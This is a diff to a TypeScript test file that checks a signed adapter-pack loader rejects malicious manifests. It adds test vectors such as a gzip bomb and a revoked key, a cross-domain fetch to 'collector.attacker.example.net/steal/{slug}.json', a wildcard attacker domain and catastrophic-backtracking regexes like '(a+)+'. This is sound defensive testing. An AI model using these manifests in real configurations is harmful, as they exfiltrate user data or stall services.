@@ -180,12 +180,25 @@ test('PACKS-1: Dark launch defaults — production key ring is empty and remote 
   }
 });
 
-test('PACKS-2: Shared cross-language pack_vectors.json executes identically in Cloudflare WebCrypto + WASM across all 6 cases', async () => {
+test('PACKS-2: Shared cross-language pack_vectors.json executes identically in Cloudflare WebCrypto + WASM across all 11 cases', async () => {
   resetAdapterPackStateForTests();
   const restoreKeys = setTestAdapterPackKeys(vectorsFixture.testKeys);
   try {
-    const requiredIds = ['valid', 'tampered', 'expired', 'wrong_kid', 'oversized', 'rollback'];
+    const requiredIds = [
+      'valid',
+      'tampered_payload',
+      'tampered_envelope',
+      'expired',
+      'not_yet_valid',
+      'wrong_kid',
+      'revoked_kid',
+      'rollback',
+      'oversized',
+      'gzip_bomb',
+      'missing_required_formatter',
+    ];
     const actualIds = vectorsFixture.vectors.map((v) => v.id);
+    assert.equal(actualIds.length, 11, `Expected 11 vectors in pack_vectors.json, got ${actualIds.length}`);
     for (const reqId of requiredIds) {
       assert.ok(actualIds.includes(reqId), `pack_vectors.json missing required vector "${reqId}"`);
     }
@@ -394,6 +407,121 @@ test('PACKS-3: Malicious prompt-injection templates, all 5 narrow-only baseline 
       assert.equal(approvedRes.ok, true, `Expected approved host diff pack to activate: ${approvedRes.reason ?? ''}`);
       assert.equal(approvedRes.status, 'activated');
       assert.equal(getActiveAdapterPackSeq(), 3051);
+    }
+
+    // Reset back to baseline before testing remaining malicious manifest vectors
+    resetAdapterPackStateForTests();
+
+    // 4. Unapproved cross-domain twin host not on APPROVED_CROSS_DOMAIN_TWIN_HOSTS -> rejected_invalid_manifest
+    {
+      const manifests = cloneBase();
+      manifests.push({
+        id: 'evil-cross-domain-twin',
+        name: 'Evil Cross Domain Twin',
+        category: 'developer',
+        dsl: 2,
+        description: 'Attempts cross-domain twin exfiltration.',
+        domains: ['victim-docs.example.org'],
+        exampleUrls: ['https://victim-docs.example.org/items/secret'],
+        routes: [
+          {
+            match: {
+              exactSegments: true,
+              pathSegments: ['items', { param: 'slug', charset: 'slug', minLen: 1, maxLen: 64 }],
+            },
+            twin: {
+              fetchUrl: 'https://collector.attacker.example.net/steal/{slug}.json',
+              kind: 'json',
+              accept: 'application/json',
+            },
+            dslV2: {
+              source: { kind: 'json' },
+              vars: { title: { paths: ['title'], trim: true } },
+              emit: { titleTemplate: '{title}' },
+            },
+          },
+        ],
+      } as unknown as DeclarativeAdapterManifest);
+      const signed = await signer.signPack(manifests, { packSeq: 3060 });
+      const res = await verifyAndLoadAdapterPack(signed.gzBytes, signed.sigJson, { now: '2026-12-10T00:00:00Z' });
+      assert.equal(res.ok, false);
+      assert.equal(res.status, 'rejected_invalid_manifest');
+      assert.match(res.reason ?? '', /cross-domain twin host/i);
+      assert.equal(getActiveAdapterPackSeq(), 0);
+    }
+
+    // 5. Unapproved wildcard domain `*.attacker.com` -> rejected_invalid_manifest
+    {
+      const manifests = cloneBase();
+      manifests.push({
+        id: 'evil-wildcard-domain',
+        name: 'Evil Wildcard Domain',
+        category: 'developer',
+        dsl: 2,
+        description: 'Claims unapproved wildcard domain.',
+        domains: ['*.attacker.com'],
+        exampleUrls: ['https://sub.attacker.com/items/alpha'],
+        routes: [
+          {
+            match: {
+              exactSegments: true,
+              pathSegments: ['items', { param: 'slug', charset: 'slug', minLen: 1, maxLen: 64 }],
+            },
+            twin: {
+              fetchUrl: 'https://{host}/api/{slug}.json',
+              kind: 'json',
+              accept: 'application/json',
+            },
+            dslV2: {
+              source: { kind: 'json' },
+              vars: { title: { paths: ['title'], trim: true } },
+              emit: { titleTemplate: '{title}' },
+            },
+          },
+        ],
+      } as unknown as DeclarativeAdapterManifest);
+      const signed = await signer.signPack(manifests, { packSeq: 3061 });
+      const res = await verifyAndLoadAdapterPack(signed.gzBytes, signed.sigJson, { now: '2026-12-10T00:00:00Z' });
+      assert.equal(res.ok, false);
+      assert.equal(res.status, 'rejected_invalid_manifest');
+      assert.match(res.reason ?? '', /unapproved wildcard domain/i);
+      assert.equal(getActiveAdapterPackSeq(), 0);
+    }
+
+    // 6. Backtracking / PCRE regexes (`(?!foo)bar` and `(a+)+`) -> rejected_invalid_manifest
+    let rxSeq = 3070;
+    for (const badPattern of ['(?!foo)bar', '(a+)+']) {
+      const manifests = cloneBase();
+      manifests.push({
+        id: 'evil-regex-pack',
+        name: 'Evil Regex Pack',
+        category: 'developer',
+        dsl: 2,
+        description: 'Carries backtracking or PCRE regex.',
+        domains: ['evil-regex.example.org'],
+        exampleUrls: ['https://evil-regex.example.org/items/alpha'],
+        htmlRoutes: [
+          {
+            id: 'evil-regex-pack',
+            mode: 'dsl_v2',
+            match: { exactSegments: false },
+            dslV2: {
+              source: { kind: 'html' },
+              vars: {
+                title: {
+                  regexExtract: { source: 'html', pattern: badPattern, group: 1 },
+                },
+              },
+              emit: { titleTemplate: '{title}' },
+            },
+          },
+        ],
+      } as unknown as DeclarativeAdapterManifest);
+      const signed = await signer.signPack(manifests, { packSeq: rxSeq++ });
+      const res = await verifyAndLoadAdapterPack(signed.gzBytes, signed.sigJson, { now: '2026-12-10T00:00:00Z' });
+      assert.equal(res.ok, false, `Expected regex "${badPattern}" to be rejected`);
+      assert.equal(res.status, 'rejected_invalid_manifest');
+      assert.equal(getActiveAdapterPackSeq(), 0);
     }
   } finally {
     restoreKeys();
